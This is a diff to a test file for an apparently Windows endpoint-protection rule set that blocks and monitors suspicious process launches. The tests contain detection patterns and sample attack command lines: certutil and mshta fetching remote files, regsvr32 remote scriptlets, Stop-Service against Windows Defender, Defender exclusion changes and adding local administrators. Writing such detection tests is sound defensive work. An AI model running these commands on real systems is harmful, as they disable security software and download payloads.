@@ -30,7 +30,7 @@ class FakeApiGuardClient:
     def __init__(self, *, version=None, anchor_pid: int = 0,
                  fail_open: int | None = None, fail_set_rules: int | None = None):
         self.version_info = {
-            "abi_version": 1, "driver_version": "1.7.1", "max_rules": 256,
+            "abi_version": 1, "driver_version": "1.7.2", "max_rules": 256,
             "max_events": 128, "event_batch": 16, "callback_mask": 0x3F,
             "max_owners": 2, "events_per_owner": 64,
         }
@@ -185,14 +185,14 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
 
     rules = builtin_system_rules()
     assert len(rules) == len(builtin_rule_summaries()) == 224
-    assert sum(1 for r in rules if r["action"] == "block") == 160
+    assert sum(1 for r in rules if r["action"] == "block") == 162
     counts = Counter((r["type"], r["action"]) for r in rules)
     assert counts[("process_access", "block")] == 54
     assert counts[("registry", "block")] == 20
-    assert counts[("process_create", "block")] == 86
+    assert counts[("process_create", "block")] == 88
     assert counts[("process_access", "monitor")] == 1
-    assert counts[("registry", "monitor")] == 28
-    assert counts[("process_create", "monitor")] == 18
+    assert counts[("registry", "monitor")] == 27
+    assert counts[("process_create", "monitor")] == 17
     assert counts[("kernel_image", "monitor")] == 7
     assert counts[("thread_create", "monitor")] == 10
     assert counts[("kernel_image", "block")] == 0
@@ -431,7 +431,8 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     # process_access 0x7B already blocks terminate handles from every caller.
     assert ("*", "taskkill.exe", "*msmpeng.exe*") not in process_create_blocks
     assert ("*", "taskkill.exe", "*securityhealthservice.exe*") not in process_create_blocks
-    assert ("*", "p*w*sh*.exe", "*stop-service*windefend*") in process_create_blocks
+    assert ("*", "p*w*sh*.exe", "*stop-service*w*defend*") in process_create_blocks
+    assert ("*", "p*w*sh*.exe", "*stop-service*windefend*") not in process_create_blocks
     assert ("*", "p*w*sh*.exe", "*set-service*windefend*disabled*") in process_create_blocks
     assert ("*", "p*w*sh*.exe", "*set-service*disabled*windefend*") in process_create_blocks
     assert ("*", "p*w*sh*.exe", "*set-service*windefend*stop*") in process_create_blocks
@@ -440,7 +441,7 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     assert ("winlogon.exe", "regsvr32.exe", "*") in process_create_blocks
     assert ("services.exe", "regsvr32.exe", "*") in process_create_blocks
     assert ("*", "wmic.exe", "*process*call*create*p*w*sh* -enc*") in process_create_blocks
-    assert ("*", "certutil.exe", "*-urlcache*http*") in process_create_blocks
+    assert ("*", "certutil.exe", "*-urlcache*://*") in process_create_blocks
     assert ("*", "reg.exe", r"*delete*microsoft\windows defender*") in process_create_blocks
     for suffix in (r"\users\public\*", r"\windows\temp\*", r"\downloads\*", r"\appdata\*"):
         assert ("*", "sc.exe", "*binpath*" + suffix) in process_create_blocks
@@ -461,11 +462,16 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     assert not any(t in ("cscript.exe", "wscript.exe") for _, t, _ in process_create_blocks)
     # Fused process_create value rules: http(s) and javascript:/vbscript: each
     # collapse to one wildcard; downloads staging is blocked for these hosts.
-    assert ("*", "mshta.exe", "*http*//*") in process_create_blocks
+    assert ("*", "mshta.exe", "*://*") in process_create_blocks
+    assert ("*", "mshta.exe", r"*\\*") in process_create_blocks
+    assert ("*", "mshta.exe", "*http*//*") not in process_create_blocks
     assert ("*", "mshta.exe", "*script:*") in process_create_blocks
-    assert ("*", "regsvr32.exe", "*/i:*http*") in process_create_blocks
+    assert ("*", "regsvr32.exe", "*/i:*://*") in process_create_blocks
+    assert ("*", "regsvr32.exe", r"*\users\public\*") in process_create_blocks
     assert fnmatch.fnmatchcase('regsvr32 /i:"https://x/a.sct" scrobj.dll',
-                               "*/i:*http*")
+                               "*/i:*://*")
+    assert fnmatch.fnmatchcase(r"mshta \\evil\share\a.hta", r"*\\*")
+    assert not fnmatch.fnmatchcase(r"mshta C:\Users\a\a.hta", r"*\\*")
     for target in ("mshta.exe", "*script.exe", "regsvr32.exe", "schtasks.exe", "rundll32.exe"):
         assert ("*", target.lower(), r"*\downloads\*") in process_create_blocks
     assert ("*", "schtasks.exe", r"*\windows\temp\*") in process_create_blocks
@@ -498,10 +504,11 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     assert not any("net.firewallprofile" in v for _, v, _ in pc_monitors)
     assert ("*.exe", "*", "w3wp.exe") in pc_monitors
     assert not any(c == "w3wp.exe" and t != "*.exe" for t, _, c in pc_monitors)
-    # net1.exe bypass closed by fusing net.exe and net1.exe onto net*.exe.
-    assert ("net*.exe", "*user* /add*", "*") in pc_monitors
-    assert ("net*.exe", "*localgroup*administrators* /add*", "*") in pc_monitors
-    assert not any(t == "net.exe" for t, _, _ in pc_monitors)
+    assert ("p*w*sh*.exe", "*mppreference*exclusion*", "*") in pc_monitors
+    assert not any("add-mppreference" in v for _, v, _ in pc_monitors)
+    assert ("net*.exe", "* /add*", "*") in pc_monitors
+    assert not any(v in ("*user* /add*", "*localgroup*administrators* /add*")
+                   for _, v, _ in pc_monitors)
     # URL-cache monitor retired: the HTTP(S) form is now blocked and non-HTTP
     # urlcache usage is too rare to justify a slot.
     assert not any(t == "certutil.exe" for t, _, _ in pc_monitors)
@@ -545,6 +552,9 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
         r"hku\*\software\classes\ms*\curver",
     ):
         assert (dropped_round14, "") not in reg_monitor_keys
+    # Round 15: legacy UserInitMprLogonScript monitor retired to fund the
+    # regsvr32 Users\Public block.
+    assert not any("userinitmprlogonscript" in v for _, v in reg_monitor_keys)
     # 10th round: Windows key / Active Setup / Session Manager Environment
     # specific monitors folded or removed; value-specific IFEO monitors folded
     # into one whole-IFEO monitor.
@@ -684,17 +694,41 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     assert not _wc(sense_pattern, "taskkill /im MySenseApp.exe /f")
     assert not _wc(sense_pattern, "taskkill /im SenseHelper.exe /f")
     # certutil block covers inline/-split URL cache downloads and rejects safe queries.
-    cert_pattern = r"*-urlcache*http*"
+    cert_pattern = r"*-urlcache*://*"
     assert _wc(cert_pattern, "certutil -urlcache -f http://x/a.exe a.exe")
     assert _wc(cert_pattern, "certutil -urlcache -split -f https://x/a.exe")
+    assert _wc(cert_pattern, "certutil -urlcache -split -f ftp://x/a.exe")
     assert not _wc(cert_pattern, "certutil -hashfile C:\\Windows\\notepad.exe SHA256")
     # net1.exe alias covered by net*.exe without losing net.exe.
     net_pattern = r"net*.exe"
     assert _wc(net_pattern, "net.exe") and _wc(net_pattern, "net1.exe")
     # PowerShell service-cmdlet tamper patterns: only the tamper verbs match.
-    assert _wc(r"*stop-service*windefend*", "powershell -Command Stop-Service WinDefend -Force")
-    assert _wc(r"*stop-service*windefend*", "pwsh -Command Stop-Service -Name WinDefend -Force")
-    assert not _wc(r"*stop-service*windefend*", "powershell -Command Stop-Service Spooler")
+    assert _wc(r"*stop-service*w*defend*", "powershell -Command Stop-Service WinDefend -Force")
+    assert _wc(r"*stop-service*w*defend*", "pwsh -Command Stop-Service -Name WinDefend -Force")
+    assert _wc(r"*stop-service*w*defend*",
+               "powershell -Command Stop-Service -DisplayName 'Windows Defender Antivirus Service' -Force")
+    assert _wc(r"*stop-service*w*defend*",
+               "powershell -Command Stop-Service -DisplayName 'Windows Defender Firewall' -Force")
+    assert not _wc(r"*stop-service*w*defend*", "powershell -Command Stop-Service Spooler")
+    assert not _wc(r"*stop-service*w*defend*", "powershell -Command Get-Service WinDefend")
+    # Round 15 URL scheme / UNC coverage.
+    assert _wc(r"*://*", "mshta https://evil/x.hta")
+    assert _wc(r"*://*", "mshta ftp://evil/x.hta")
+    assert not _wc(r"*://*", r"mshta C:\Users\a\x.hta")
+    assert _wc(r"*\\*", r"mshta \\evil\share\x.hta")
+    assert not _wc(r"*\\*", r"mshta C:\Users\a\x.hta")
+    assert _wc(r"*/i:*://*", 'regsvr32 /i:"ftp://x/a.sct" scrobj.dll')
+    assert not _wc(r"*/i:*://*", r"regsvr32 /i:C:\Windows\a.scr scrobj.dll")
+    # Round 15: Add/Set/Remove-MpPreference exclusion families are monitored.
+    for cmd in ("powershell Add-MpPreference -ExclusionPath C:\\x",
+                "powershell Set-MpPreference -ExclusionExtension .exe",
+                "pwsh Remove-MpPreference -ExclusionProcess foo.exe"):
+        assert _wc(r"*mppreference*exclusion*", cmd)
+    assert not _wc(r"*mppreference*exclusion*", "powershell Get-MpPreference")
+    # net /add fusion: both user and group additions still match, netstat does not.
+    assert _wc(r"* /add*", "net1 user test P@ss /add")
+    assert _wc(r"* /add*", "net localgroup administrators test /add")
+    assert not _wc(r"* /add*", "netstat -ano")
     for disabled_cmd in (
         'powershell -Command "Set-Service -Name WinDefend -StartupType Disabled"',
         'pwsh -Command "Set-Service -StartupType Disabled -Name WinDefend"',
